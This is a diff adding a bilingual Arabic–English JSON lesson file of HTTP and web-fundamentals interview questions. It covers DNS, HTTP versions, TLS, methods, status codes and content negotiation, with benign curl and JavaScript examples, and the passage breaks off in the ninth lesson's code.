@@ -1,0 +1,1897 @@
+{
+  "id": "http",
+  "name": {
+    "ar": "HTTP وأساسيات الويب",
+    "en": "HTTP & Web Fundamentals"
+  },
+  "lessons": [
+    {
+      "id": "http-l01",
+      "section": {
+        "ar": "الويب بيشتغل إزاي",
+        "en": "How the Web Works"
+      },
+      "title": {
+        "ar": "إيه اللي بيحصل لما تكتب URL في المتصفح وتدوس Enter؟",
+        "en": "What happens when you type a URL into the browser and press Enter?"
+      },
+      "short": {
+        "ar": "المتصفح بيحوّل الاسم لـ IP عن طريق DNS، يفتح connection (TCP + TLS أو QUIC)، يبعت HTTP request، ياخد الـ response ويعمل parse و render للصفحة.",
+        "en": "The browser resolves the domain to an IP via DNS, opens a connection (TCP + TLS, or QUIC), sends an HTTP request, receives the response, then parses and renders the page."
+      },
+      "points": {
+        "ar": [
+          "- المتصفح بيعمل parse للـ URL، ولو الدومين في قايمة HSTS بيحوّل لـ `https` على طول، وبيشيّك على الـ cache بتاعه الأول.",
+          "- **DNS**: بيدوّر في cache المتصفح ثم الـ OS ثم الـ resolver (بتاع الـ ISP أو 1.1.1.1)، واللي بيسأل root ثم TLD (`.com`) ثم الـ authoritative server لحد ما يرجع IP، والنتيجة بتتخزن لمدة الـ TTL.",
+          "- **Connection**: TCP 3-way handshake وبعدها TLS handshake (TLS 1.3 = round trip واحد)، أو في HTTP/3 بيستخدم QUIC فوق UDP والاتنين بيحصلوا مع بعض.",
+          "- **HTTP**: بيبعت `GET /` مع headers زي `Host` و `Accept` و `Cookie`؛ الطلب ممكن يعدي على CDN أو load balancer قبل ما يوصل للـ app server.",
+          "- **Rendering**: HTML يتحول لـ DOM، الـ CSS لـ CSSOM، يتعمل render tree ثم layout ثم paint ثم composite، وكل resource تانية (CSS/JS/صور) بتعمل requests جديدة."
+        ],
+        "en": [
+          "- The browser parses the URL, upgrades to `https` if the domain is on the HSTS list, and checks its own cache first.",
+          "- **DNS**: browser cache → OS cache → recursive resolver (ISP or 1.1.1.1), which asks root → TLD (`.com`) → authoritative server and returns an IP, cached for the record's TTL.",
+          "- **Connection**: TCP 3-way handshake, then the TLS handshake (one round trip in TLS 1.3); with HTTP/3 it is QUIC over UDP, which combines both.",
+          "- **HTTP**: it sends `GET /` with headers like `Host`, `Accept`, `Cookie`; the request may pass through a CDN or load balancer before reaching the app server.",
+          "- **Rendering**: HTML → DOM, CSS → CSSOM, render tree → layout → paint → composite; every sub-resource (CSS/JS/images) triggers more requests."
+        ]
+      },
+      "say": "First the browser resolves the domain through DNS, walking from its own cache to a recursive resolver that finds the authoritative server. Then it opens a TCP connection and does a TLS handshake, or uses QUIC for HTTP/3. It sends the HTTP request, usually through a CDN or load balancer, gets HTML back, and builds the DOM and CSSOM, then does layout and paint while it fetches the other resources.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# 1) DNS: name -> IP (cached for the TTL, here 300s)\n$ dig +noall +answer example.com\nexample.com.   300   IN   A   93.184.215.14\n\n# 2) TCP handshake        3) TLS 1.3 handshake        4) HTTP\nClient ---SYN--------> Server   ClientHello + key share -->   GET / HTTP/1.1\nClient <--SYN/ACK----- Server   <-- ServerHello, cert,        Host: example.com\nClient ---ACK--------> Server       Finished                  Accept: text/html\n\n# 5) Browser rendering pipeline\nHTML -> DOM ┐\n            ├-> Render tree -> Layout -> Paint -> Composite\nCSS -> CSSOM┘\n",
+        "try": {
+          "ar": "جرّب `curl -v https://example.com` عندك وشوف خطوات الـ connection والـ TLS والـ headers في الـ output.",
+          "en": "Run `curl -v https://example.com` locally and spot the connection, TLS and header steps in the output."
+        }
+      }
+    },
+    {
+      "id": "http-l02",
+      "section": {
+        "ar": "الويب بيشتغل إزاي",
+        "en": "How the Web Works"
+      },
+      "title": {
+        "ar": "إيه الفرق بين HTTP/1.1 و HTTP/2 و HTTP/3؟",
+        "en": "What is the difference between HTTP/1.1, HTTP/2 and HTTP/3?"
+      },
+      "short": {
+        "ar": "HTTP/1.1 نصّي وطلب واحد في المرة على الـ connection، HTTP/2 binary وبيعمل multiplexing لطلبات كتير على TCP connection واحدة، و HTTP/3 نفس الفكرة بس فوق QUIC (UDP) فبيحل head-of-line blocking بتاع TCP.",
+        "en": "HTTP/1.1 is text-based with one request at a time per connection; HTTP/2 is binary and multiplexes many streams over one TCP connection; HTTP/3 does the same over QUIC (UDP), removing TCP head-of-line blocking."
+      },
+      "points": {
+        "ar": [
+          "- **HTTP/1.1**: نص، فيه keep-alive بس الطلبات على نفس الـ connection بتستنى بعض (head-of-line blocking)، فالمتصفح بيفتح حوالي 6 connections لكل origin.",
+          "- **HTTP/2**: binary framing و multiplexing (streams كتير على connection واحدة)، وضغط headers بـ HPACK. الـ server push عمليًا اتشال من المتصفحات.",
+          "- بس في HTTP/2 لو packet واحدة ضاعت، TCP بيوقّف كل الـ streams لحد ما تتبعت تاني، وده head-of-line blocking على مستوى TCP.",
+          "- **HTTP/3**: فوق QUIC على UDP، كل stream مستقل، الـ handshake أسرع (TLS 1.3 جوه QUIC، و 0-RTT للـ resumption)، و connection migration لما تنقل من Wi-Fi لـ 4G.",
+          "- المتصفح بيعرف إن السيرفر بيدعم HTTP/3 من header `Alt-Svc` أو من DNS record نوعه `HTTPS`."
+        ],
+        "en": [
+          "- **HTTP/1.1**: text protocol with keep-alive, but requests on one connection queue behind each other (head-of-line blocking), so browsers open about 6 connections per origin.",
+          "- **HTTP/2**: binary framing, multiplexing many streams over one connection, HPACK header compression. Server push is effectively dropped by browsers.",
+          "- But in HTTP/2 a single lost packet stalls every stream until TCP retransmits it: head-of-line blocking at the TCP layer.",
+          "- **HTTP/3**: runs on QUIC over UDP, streams are independent, handshake is faster (TLS 1.3 built in, 0-RTT resumption), and connections survive network changes (Wi-Fi to 4G).",
+          "- Browsers discover HTTP/3 support via the `Alt-Svc` header or an `HTTPS` DNS record."
+        ]
+      },
+      "say": "HTTP/1.1 is a text protocol where each connection handles one request at a time, so browsers open several connections. HTTP/2 is binary and multiplexes many requests over a single TCP connection with header compression, but a lost packet still blocks everything at the TCP level. HTTP/3 moves to QUIC over UDP, so streams are independent and the handshake is faster, which helps a lot on mobile networks.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# Check which protocol a server negotiates\n$ curl -sI --http2 https://www.cloudflare.com -o /dev/null -w '%{http_version}\\n'\n2\n\n# HTTP/3 (needs a curl build with HTTP/3 support)\n$ curl -sI --http3 https://www.cloudflare.com -o /dev/null -w '%{http_version}\\n'\n3\n\n# The server advertises HTTP/3 in a response header:\nalt-svc: h3=\":443\"; ma=86400\n",
+        "try": {
+          "ar": "افتح DevTools → Network وفعّل عمود Protocol، وشوف المواقع المختلفة بتستخدم h2 ولا h3.",
+          "en": "Open DevTools → Network, enable the Protocol column, and see which sites use h2 vs h3."
+        }
+      }
+    },
+    {
+      "id": "http-l03",
+      "section": {
+        "ar": "الويب بيشتغل إزاي",
+        "en": "How the Web Works"
+      },
+      "title": {
+        "ar": "HTTPS بيشتغل إزاي؟ إيه اللي بيحصل في الـ TLS handshake؟",
+        "en": "How does HTTPS work? What happens in the TLS handshake?"
+      },
+      "short": {
+        "ar": "HTTPS هو HTTP فوق TLS. الـ handshake بيثبت هوية السيرفر بالـ certificate، وبيتفق الطرفين على مفتاح symmetric بـ (EC)DHE، وبعدها كل البيانات بتتشفر بيه.",
+        "en": "HTTPS is HTTP over TLS. The handshake authenticates the server with its certificate and agrees on a symmetric key using (EC)DHE; all data is then encrypted with that key."
+      },
+      "points": {
+        "ar": [
+          "- TLS بيدّيك 3 حاجات: **encryption** (محدش يقرا)، **integrity** (محدش يعدّل)، و **authentication** (إنت بتكلم السيرفر الصح).",
+          "- في TLS 1.3: الـ client يبعت `ClientHello` (الـ ciphers، الـ key share، و SNI = اسم الدومين)، السيرفر يرد بـ `ServerHello` + الـ certificate + `Finished`، يعني round trip واحد.",
+          "- المتصفح بيتحقق من الـ certificate chain لحد root CA موثوق، وإن الدومين مطابق، وإنه مش expired.",
+          "- الـ asymmetric crypto بتستخدم بس للـ key exchange والتوقيع؛ البيانات نفسها بتتشفر symmetric (AES-GCM أو ChaCha20) لأنه أسرع بكتير.",
+          "- خلي بالك: `Strict-Transport-Security` (HSTS) بيجبر المتصفح يستخدم HTTPS دايمًا ويمنع downgrade attacks."
+        ],
+        "en": [
+          "- TLS gives you three things: **encryption** (no one can read), **integrity** (no one can tamper), and **authentication** (you are talking to the right server).",
+          "- In TLS 1.3 the client sends `ClientHello` (ciphers, key share, SNI = hostname), and the server replies with `ServerHello` + certificate + `Finished`: one round trip.",
+          "- The browser validates the certificate chain up to a trusted root CA, checks the hostname matches, and that it has not expired.",
+          "- Asymmetric crypto is only used for key exchange and signatures; the actual data is encrypted symmetrically (AES-GCM or ChaCha20) because it is much faster.",
+          "- Note: `Strict-Transport-Security` (HSTS) makes the browser always use HTTPS and blocks downgrade attacks."
+        ]
+      },
+      "say": "HTTPS is just HTTP inside a TLS tunnel. During the handshake the client and server agree on a shared key with ephemeral Diffie-Hellman, and the server proves its identity with a certificate signed by a trusted CA. After that everything is encrypted with a fast symmetric cipher. TLS 1.3 does all of this in a single round trip.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "$ curl -v https://example.com -o /dev/null 2>&1 | grep -E 'SSL|TLS|subject|issuer|ALPN'\n* ALPN: curl offers h2,http/1.1\n* SSL connection using TLSv1.3 / TLS_AES_256_GCM_SHA384\n* ALPN: server accepted h2\n*  subject: CN=example.com\n*  issuer: C=US; O=DigiCert Inc; CN=DigiCert Global G3 TLS ECC SHA384 2020 CA1\n\n# Inspect the certificate chain directly\n$ openssl s_client -connect example.com:443 -servername example.com </dev/null\n",
+        "try": {
+          "ar": "اضغط على أيقونة القفل جنب الـ URL في المتصفح وشوف الـ certificate chain والـ issuer.",
+          "en": "Click the padlock next to the URL in your browser and inspect the certificate chain and issuer."
+        }
+      }
+    },
+    {
+      "id": "http-l04",
+      "section": {
+        "ar": "أساسيات HTTP",
+        "en": "HTTP Essentials"
+      },
+      "title": {
+        "ar": "إيه الـ HTTP methods؟ وإيه معنى safe و idempotent؟",
+        "en": "What are the HTTP methods, and what do safe and idempotent mean?"
+      },
+      "short": {
+        "ar": "الـ safe method مبتغيرش state على السيرفر (GET, HEAD, OPTIONS). الـ idempotent يعني لو كررت نفس الطلب كذا مرة الأثر النهائي زي مرة واحدة (GET, PUT, DELETE). POST لا ده ولا ده.",
+        "en": "A safe method does not change server state (GET, HEAD, OPTIONS). Idempotent means repeating the same request has the same effect as sending it once (GET, PUT, DELETE). POST is neither."
+      },
+      "points": {
+        "ar": [
+          "- `GET` قراءة، `POST` إنشاء أو action، `PUT` استبدال كامل، `PATCH` تعديل جزئي، `DELETE` مسح، `HEAD` زي GET من غير body، `OPTIONS` بيسأل إيه المسموح (وبيستخدم في الـ CORS preflight).",
+          "- كل safe method هي idempotent، بس العكس مش صح: `DELETE` بيغير state بس تكراره نفس النتيجة.",
+          "- idempotent بتتكلم عن الأثر على السيرفر مش الـ response: أول `DELETE` ممكن يرجع 204 والتاني 404، وده عادي.",
+          "- `PATCH` مش مضمون إنه idempotent (مثلا \"زوّد الرصيد 10\").",
+          "- ليه مهم؟ الـ proxies والـ clients بيعملوا retry أوتوماتيك للـ idempotent بأمان؛ وللـ POST الحساس زي الدفع بنستخدم `Idempotency-Key` header عشان نمنع التكرار."
+        ],
+        "en": [
+          "- `GET` reads, `POST` creates or triggers an action, `PUT` replaces, `PATCH` partially updates, `DELETE` removes, `HEAD` is GET without a body, `OPTIONS` asks what is allowed (used by the CORS preflight).",
+          "- Every safe method is idempotent, but not the other way round: `DELETE` changes state, yet repeating it gives the same end result.",
+          "- Idempotency is about the effect on the server, not the response: the first `DELETE` may return 204 and the second 404, and that is fine.",
+          "- `PATCH` is not guaranteed to be idempotent (e.g. \"increase balance by 10\").",
+          "- Why it matters: clients and proxies can safely retry idempotent requests; for sensitive POSTs like payments we use an `Idempotency-Key` header to avoid duplicates."
+        ]
+      },
+      "say": "Safe methods like GET and HEAD only read data and never change state. Idempotent means sending the same request twice leaves the server in the same state as sending it once, which is true for GET, PUT and DELETE but not POST. That is why retries are safe for PUT, and why payment APIs ask for an Idempotency-Key on POST.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "// In-memory \"server\" to compare POST vs PUT when a client retries\nconst db = new Map();\nlet nextId = 1;\n\nfunction post(body) {            // not idempotent: creates a new row each time\n  const id = nextId++;\n  db.set(id, body);\n  return { status: 201, id };\n}\nfunction put(id, body) {         // idempotent: same final state every time\n  const existed = db.has(id);\n  db.set(id, body);\n  return { status: existed ? 200 : 201, id };\n}\n\npost({ item: 'book' });\npost({ item: 'book' });          // network retry -> duplicate order!\nconsole.log('after 2x POST:', db.size, 'orders');\n\nput(100, { item: 'pen' });\nput(100, { item: 'pen' });       // retry is harmless\nconsole.log('after 2x PUT :', db.size, 'orders (PUT added only one)');\n\n// Idempotency-Key: the server remembers the first result for a key\nconst seen = new Map();\nfunction payOnce(key, amount) {\n  if (seen.has(key)) return { ...seen.get(key), replayed: true };\n  const result = { status: 201, charged: amount };\n  seen.set(key, result);\n  return result;\n}\nconsole.log(payOnce('k-123', 50));\nconsole.log(payOnce('k-123', 50)); // same response, no second charge\n",
+        "try": {
+          "ar": "خلي `payOnce` تاخد key مختلف في الطلب التاني وشوف إن الدفع اتكرر.",
+          "en": "Call `payOnce` with a different key the second time and watch the charge repeat."
+        }
+      }
+    },
+    {
+      "id": "http-l05",
+      "section": {
+        "ar": "أساسيات HTTP",
+        "en": "HTTP Essentials"
+      },
+      "title": {
+        "ar": "اشرح عائلات الـ status codes. وإيه الفرق بين 400 و 422 و 409؟",
+        "en": "Explain the status code families. What is the difference between 400, 422 and 409?"
+      },
+      "short": {
+        "ar": "1xx معلومات، 2xx نجاح، 3xx redirect، 4xx غلط من الـ client، 5xx غلط من السيرفر. 400 = الطلب نفسه مش مفهوم (JSON بايظ)، 422 = مفهوم بس البيانات مش valid، 409 = تعارض مع الـ state الحالية.",
+        "en": "1xx informational, 2xx success, 3xx redirection, 4xx client error, 5xx server error. 400 = the request is malformed (broken JSON), 422 = well-formed but fails validation, 409 = conflicts with the current state."
+      },
+      "points": {
+        "ar": [
+          "- **2xx**: `200 OK`، `201 Created` (ومعاه `Location` للـ resource الجديدة)، `204 No Content` (نجاح من غير body).",
+          "- **3xx**: `301/308` دايم، `302/307` مؤقت، `304 Not Modified` للـ cache. **1xx**: زي `101 Switching Protocols` للـ WebSocket و `103 Early Hints`.",
+          "- **4xx**: `400`، `401`، `403`، `404`، `405 Method Not Allowed`، `409`، `422`، `429 Too Many Requests` (مع `Retry-After`).",
+          "- `400 Bad Request`: الـ syntax غلط، JSON مش بيتعمل له parse أو parameter بنوع غلط. `422 Unprocessable Content`: الـ JSON سليم بس الـ email مثلا مش valid، وده اللي Laravel بيرجعه في الـ validation.",
+          "- `409 Conflict`: الطلب سليم بس بيتعارض مع حالة الـ resource: email متسجل قبل كده أو version قديمة في optimistic locking."
+        ],
+        "en": [
+          "- **2xx**: `200 OK`, `201 Created` (with a `Location` header for the new resource), `204 No Content` (success with no body).",
+          "- **3xx**: `301/308` permanent, `302/307` temporary, `304 Not Modified` for caching. **1xx**: e.g. `101 Switching Protocols` for WebSockets and `103 Early Hints`.",
+          "- **4xx**: `400`, `401`, `403`, `404`, `405 Method Not Allowed`, `409`, `422`, `429 Too Many Requests` (with `Retry-After`).",
+          "- `400 Bad Request`: the syntax is wrong, JSON cannot be parsed or a parameter has the wrong type. `422 Unprocessable Content`: valid JSON but, say, an invalid email; Laravel returns this for validation errors.",
+          "- `409 Conflict`: a valid request that clashes with the resource state, like an email already registered or a stale version in optimistic locking."
+        ]
+      },
+      "say": "The first digit tells you who is responsible: 2xx means success, 3xx means go somewhere else, 4xx means the client sent something wrong, and 5xx means the server failed. I use 400 when the request itself is malformed, like broken JSON, 422 when it parses fine but fails validation, and 409 when it conflicts with existing state, like a duplicate email.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "// Pick the right status for a \"create user\" endpoint\nconst existingEmails = new Set(['mona@example.com']);\n\nfunction createUser(rawBody) {\n  let body;\n  try {\n    body = JSON.parse(rawBody);\n  } catch {\n    return { status: 400, error: 'Malformed JSON' };\n  }\n  const errors = {};\n  if (!/^[^@\\s]+@[^@\\s]+\\.[^@\\s]+$/.test(body.email ?? '')) errors.email = 'Invalid email';\n  if ((body.password ?? '').length < 8) errors.password = 'Min 8 characters';\n  if (Object.keys(errors).length) return { status: 422, errors };\n  if (existingEmails.has(body.email)) return { status: 409, error: 'Email already registered' };\n  existingEmails.add(body.email);\n  return { status: 201, location: '/users/2' };\n}\n\nconsole.log(createUser('{\"email\": \"ali@example.com\",'));                    // 400\nconsole.log(createUser('{\"email\": \"ali\", \"password\": \"123\"}'));             // 422\nconsole.log(createUser('{\"email\": \"mona@example.com\", \"password\": \"secret123\"}')); // 409\nconsole.log(createUser('{\"email\": \"ali@example.com\", \"password\": \"secret123\"}'));  // 201\n\nconst family = (code) => ['', 'Informational', 'Success', 'Redirection', 'Client error', 'Server error'][Math.floor(code / 100)];\nconsole.log([101, 204, 304, 429, 503].map((c) => c + ' ' + family(c)).join(' | '));\n",
+        "try": {
+          "ar": "ابعت نفس الـ user الأخير مرة تانية وشوف هيرجع إيه.",
+          "en": "Send the last valid user again and see which status comes back."
+        }
+      }
+    },
+    {
+      "id": "http-l06",
+      "section": {
+        "ar": "أساسيات HTTP",
+        "en": "HTTP Essentials"
+      },
+      "title": {
+        "ar": "إيه الفرق بين 401 و 403؟",
+        "en": "What is the difference between 401 and 403?"
+      },
+      "short": {
+        "ar": "401 يعني \"أنا مش عارف إنت مين\" (مفيش أو credentials غلط) فسجل دخول. 403 يعني \"عارف إنت مين بس مش مسموحلك\"، وتسجيل الدخول تاني مش هيفرق.",
+        "en": "401 means \"I don't know who you are\" (missing or invalid credentials), so authenticate. 403 means \"I know who you are, but you're not allowed\", and logging in again won't help."
+      },
+      "points": {
+        "ar": [
+          "- رغم إن اسمها `401 Unauthorized` هي في الحقيقة **unauthenticated**: مفيش token، أو الـ token expired أو التوقيع غلط.",
+          "- الـ 401 المفروض يرجع معاها `WWW-Authenticate` header بيوضح طريقة الـ auth (مثلا `Bearer`).",
+          "- `403 Forbidden` = **unauthorized** فعلا: user عادي بيحاول يدخل admin endpoint، أو يعدل order مش بتاعه.",
+          "- في الـ frontend: على 401 اعمل refresh للـ token أو ودّيه لصفحة الـ login؛ على 403 اعرض رسالة \"مش مسموح\".",
+          "- أحيانًا بنرجع `404` بدل 403 عشان نخبي وجود الـ resource أصلا، زي GitHub مع الـ private repos."
+        ],
+        "en": [
+          "- Despite the name `401 Unauthorized`, it really means **unauthenticated**: no token, an expired token, or a bad signature.",
+          "- A 401 should include a `WWW-Authenticate` header that describes the auth scheme (e.g. `Bearer`).",
+          "- `403 Forbidden` is the real **unauthorized**: a normal user calling an admin endpoint, or editing someone else's order.",
+          "- On the frontend: on 401, refresh the token or redirect to login; on 403, show a \"not allowed\" message.",
+          "- Sometimes we return `404` instead of 403 to hide that the resource exists at all, like GitHub does for private repos."
+        ]
+      },
+      "say": "401 is about authentication: the server does not know who you are, because the token is missing or expired, so the client should log in or refresh the token. 403 is about authorization: the server knows exactly who you are, but your role does not allow this action, so retrying with the same user will not help.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# No / expired token -> 401 (authenticate, then retry)\nGET /api/admin/reports HTTP/1.1\nHost: api.example.com\n\nHTTP/1.1 401 Unauthorized\nWWW-Authenticate: Bearer error=\"invalid_token\", error_description=\"The access token expired\"\n\n# Valid token, but the user's role is \"customer\" -> 403 (retrying won't help)\nGET /api/admin/reports HTTP/1.1\nHost: api.example.com\nAuthorization: Bearer eyJhbGciOi...\n\nHTTP/1.1 403 Forbidden\nContent-Type: application/problem+json\n\n{\"title\": \"Forbidden\", \"status\": 403, \"detail\": \"Admin role required\"}\n"
+      }
+    },
+    {
+      "id": "http-l07",
+      "section": {
+        "ar": "أساسيات HTTP",
+        "en": "HTTP Essentials"
+      },
+      "title": {
+        "ar": "إيه الفرق بين 301 و 302 و 307 و 308؟",
+        "en": "What is the difference between 301, 302, 307 and 308?"
+      },
+      "short": {
+        "ar": "301 و 308 redirect دايم، 302 و 307 مؤقت. الفرق إن 307 و 308 بيضمنوا إن الـ method والـ body ميتغيروش، أما 301/302 فالمتصفحات ممكن تحوّل POST لـ GET.",
+        "en": "301 and 308 are permanent, 302 and 307 are temporary. 307 and 308 guarantee the method and body are kept; with 301/302 browsers may turn a POST into a GET."
+      },
+      "points": {
+        "ar": [
+          "- **دايم** (`301`, `308`): المتصفح ومحركات البحث بيحفظوا الـ URL الجديد وبينقلوا الـ SEO ranking ليه. خلي بالك المتصفح بيعمل cache قوي للـ 301.",
+          "- **مؤقت** (`302`, `307`): الـ URL الأصلي لسه هو الصح، زي redirect لصفحة login أو صيانة مؤقتة.",
+          "- تاريخيًا المتصفحات كانت بتحوّل POST لـ GET مع 301/302، عشان كده اتعمل 307/308 اللي بيحافظوا على الـ method والـ body، مفيدين للـ APIs.",
+          "- `303 See Other`: بيقول صراحة \"روح اعمل GET هنا\"، وده الأساس في pattern الـ Post/Redirect/Get بعد submit لفورم عشان الـ refresh ميبعتش الفورم تاني.",
+          "- مثال: نقل `http` لـ `https` أو دومين قديم لجديد = 301/308. API endpoint اتنقل وبيستقبل POST = 308."
+        ],
+        "en": [
+          "- **Permanent** (`301`, `308`): browsers and search engines remember the new URL and transfer SEO ranking. Note that browsers cache 301s aggressively.",
+          "- **Temporary** (`302`, `307`): the original URL is still canonical, e.g. a redirect to login or a temporary maintenance page.",
+          "- Historically browsers changed POST to GET on 301/302, so 307/308 were added to preserve method and body, which matters for APIs.",
+          "- `303 See Other` explicitly says \"now GET this URL\"; it is the basis of the Post/Redirect/Get pattern so a refresh does not resubmit a form.",
+          "- Examples: `http` to `https` or old domain to new = 301/308. A moved API endpoint that receives POST = 308."
+        ]
+      },
+      "say": "301 and 308 are permanent redirects, so browsers and search engines update to the new URL, while 302 and 307 are temporary. The difference within each pair is the method: with 307 and 308 a POST stays a POST with its body, while with 301 and 302 browsers may switch it to GET. After a form submit I use 303 to redirect to a GET page.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "// Response.redirect builds a redirect with a Location header\nconst codes = [301, 302, 303, 307, 308];\nconst meta = {\n  301: 'permanent, POST may become GET',\n  302: 'temporary, POST may become GET',\n  303: 'always follow with GET (Post/Redirect/Get)',\n  307: 'temporary, method + body preserved',\n  308: 'permanent, method + body preserved',\n};\nfor (const code of codes) {\n  const res = Response.redirect('https://new.example.com/api/orders', code);\n  console.log(res.status, res.headers.get('location'), '->', meta[code]);\n}\n\n// What a browser does with a POST after each redirect\nconst nextMethod = (status, method) =>\n  status === 303 || ((status === 301 || status === 302) && method === 'POST') ? 'GET' : method;\nconsole.log('POST + 302 ->', nextMethod(302, 'POST'));\nconsole.log('POST + 308 ->', nextMethod(308, 'POST'));\n",
+        "try": {
+          "ar": "جرّب `Response.redirect(url, 200)` وشوف الـ error اللي بيطلع.",
+          "en": "Try `Response.redirect(url, 200)` and see the error it throws."
+        }
+      }
+    },
+    {
+      "id": "http-l08",
+      "section": {
+        "ar": "أساسيات HTTP",
+        "en": "HTTP Essentials"
+      },
+      "title": {
+        "ar": "إيه الفرق بين 500 و 502 و 503 و 504؟",
+        "en": "What is the difference between 500, 502, 503 and 504?"
+      },
+      "short": {
+        "ar": "500 = الـ app نفسه وقع ببج. 502 = الـ proxy (nginx/LB) وصله رد بايظ أو مفيش رد من الـ upstream. 503 = السيرفر مش متاح مؤقتًا (صيانة أو ضغط). 504 = الـ proxy استنى الـ upstream والوقت خلص.",
+        "en": "500 = the application itself crashed. 502 = the proxy (nginx/LB) got an invalid or no response from upstream. 503 = temporarily unavailable (maintenance or overload). 504 = the proxy timed out waiting for upstream."
+      },
+      "points": {
+        "ar": [
+          "- `500 Internal Server Error`: exception مش متعامل معاه في الكود. شوف logs الـ app.",
+          "- `502 Bad Gateway`: الـ app process واقع أو الـ port غلط أو اتقفل الـ connection فجأة (مثلا PHP-FPM أو Node crashed). nginx هو اللي بيرجعها.",
+          "- `503 Service Unavailable`: مؤقت ومقصود غالبًا: maintenance mode (`php artisan down`) أو rate limit أو الـ instances مش healthy؛ ابعت `Retry-After`.",
+          "- `504 Gateway Timeout`: الـ upstream شغال بس بطيء: query تقيلة أو external API مش بترد، وعدّى الـ `proxy_read_timeout`.",
+          "- القاعدة: 502/504 بيطلعوا من الـ gateway عن الـ upstream، فلازم تشيّك logs الطبقتين."
+        ],
+        "en": [
+          "- `500 Internal Server Error`: an unhandled exception in the code. Check the application logs.",
+          "- `502 Bad Gateway`: the app process is down, the port is wrong, or the connection was reset (e.g. PHP-FPM or Node crashed). nginx returns it.",
+          "- `503 Service Unavailable`: temporary and often intentional: maintenance mode (`php artisan down`), load shedding, or no healthy instances; send `Retry-After`.",
+          "- `504 Gateway Timeout`: upstream is alive but too slow, e.g. a heavy query or a slow external API, exceeding `proxy_read_timeout`.",
+          "- Rule of thumb: 502/504 are produced by the gateway about its upstream, so check the logs of both layers."
+        ]
+      },
+      "say": "A 500 means our application code threw an error. 502 and 504 come from a proxy like nginx or a load balancer: 502 means the upstream gave a bad response or none at all, usually because the process crashed, and 504 means the upstream was too slow and the proxy timed out. 503 means the service is temporarily unavailable, like maintenance or overload, and should include Retry-After.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# nginx error.log patterns and what they mean\nconnect() failed (111: Connection refused) while connecting to upstream   -> 502 (app is down)\nupstream prematurely closed connection while reading response header     -> 502 (app crashed mid-request)\nupstream timed out (110: Connection timed out) while reading response     -> 504 (app too slow)\n\n# nginx settings involved\nproxy_connect_timeout 5s;\nproxy_read_timeout    60s;   # exceeded -> 504\n\n# A well-behaved 503\nHTTP/1.1 503 Service Unavailable\nRetry-After: 120\nContent-Type: application/json\n\n{\"message\": \"Down for maintenance, back in 2 minutes\"}\n"
+      }
+    },
+    {
+      "id": "http-l09",
+      "section": {
+        "ar": "أساسيات HTTP",
+        "en": "HTTP Essentials"
+      },
+      "title": {
+        "ar": "إيه أهم الـ HTTP headers؟ وإيه هو content negotiation؟",
+        "en": "What are the most important HTTP headers, and what is content negotiation?"
+      },
+      "short": {
+        "ar": "الـ headers هي metadata للطلب والرد. الـ content negotiation إن الـ client يقول عايز إيه (`Accept`، `Accept-Language`، `Accept-Encoding`) والسيرفر يختار أنسب representation ويقول اختار إيه بـ `Content-Type` و `Vary`.",
+        "en": "Headers are metadata for requests and responses. Content negotiation is the client stating preferences (`Accept`, `Accept-Language`, `Accept-Encoding`) and the server choosing the best representation, reporting it with `Content-Type` and `Vary`."
+      },
+      "points": {
+        "ar": [
+          "- **Request**: `Host`، `Accept`، `Accept-Encoding`، `Accept-Language`، `Authorization`، `Cookie`، `Content-Type` (نوع الـ body اللي باعته)، `User-Agent`، `Origin`.",
+          "- **Response**: `Content-Type`، `Content-Length`، `Content-Encoding`، `Cache-Control`، `ETag`، `Set-Cookie`، `Location`، والـ security headers.",
+          "- الـ `Accept` ممكن يبقى فيه أولويات بـ `q`: `application/json;q=0.9, text/html` يعني HTML الأول.",
+          "- لو السيرفر مش قادر يدّي أي نوع مطلوب يرجع `406 Not Acceptable`؛ ولو الـ body اللي جاله نوعه مش مدعوم يرجع `415 Unsupported Media Type`.",
+          "- `Vary: Accept-Encoding, Accept-Language` بيقول للـ cache إن الرد بيختلف حسب الـ headers دي، فيخزن نسخة لكل قيمة."
+        ],
+        "en": [
+          "- **Request**: `Host`, `Accept`, `Accept-Encoding`, `Accept-Language`, `Authorization`, `Cookie`, `Content-Type` (type of the body you send), `User-Agent`, `Origin`.",
+          "- **Response**: `Content-Type`, `Content-Length`, `Content-Encoding`, `Cache-Control`, `ETag`, `Set-Cookie`, `Location`, plus security headers.",
+          "- `Accept` can carry `q` weights: `application/json;q=0.9, text/html` means HTML first.",
+          "- If the server cannot produce any acceptable type it returns `406 Not Acceptable`; if the request body type is unsupported it returns `415 Unsupported Media Type`.",
+          "- `Vary: Accept-Encoding, Accept-Language` tells caches the response depends on those headers, so they store one copy per value."
+        ]
+      },
+      "say": "Headers carry the metadata: what the client accepts, who it is, how the body is encoded, and how long it can be cached. Content negotiation means the client sends preferences in Accept, Accept-Language and Accept-Encoding, possibly with q weights, and the server picks the best match, returns it with Content-Type, and adds Vary so caches keep separate copies.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "// Content negotiation: pick the best type the server supports\nfunction negotiate(acceptHeader, supported) {\n  const prefs = acceptHeader.split(',').map((part) => {\n    const [type, ...params] = part.trim().split(';');\n    const q = params.find((p) => p.trim().startsWith('q='));\n    return { type: type.trim(), q: q ? Number(q.split('=')[1]) : 1 };\n  }).sort((a, b) => b.q - a.q);\n\n  for (const { type, q } of prefs) {\n    if (q === 0) continue;\n    const match = supported.find((s) => type === '*/*' || type === s || (type.endsWith('/*') && s.startsWith(type.slice(0, -1))));\n    if (match) return match;\n  }\n  return null; // -> 406 Not Acceptable\n}\n\nconst req = new Request('https://api.example.com/report', {\n  headers: { Accept: 'application/xml;q=0.5, application/json;q=0.9, text/csv' },\n});\nconst type = negotiate(req.headers.get('accept'), ['application/json', 'text/csv']);\n\nconst res = new Response(type === 'text/csv' ? 'id,total\\n1,99' : '[]', {\n  status: type ? 200 : 406,\n  headers: { 'Content-Type': type ?? 'text/plain', Vary: 'Accept' },\n});\nconsole.log(res.status, res.headers.get('content-type'), '| Vary:', res.headers.get('vary'));\nconsole.log(await res.text());\n\n// Header names are 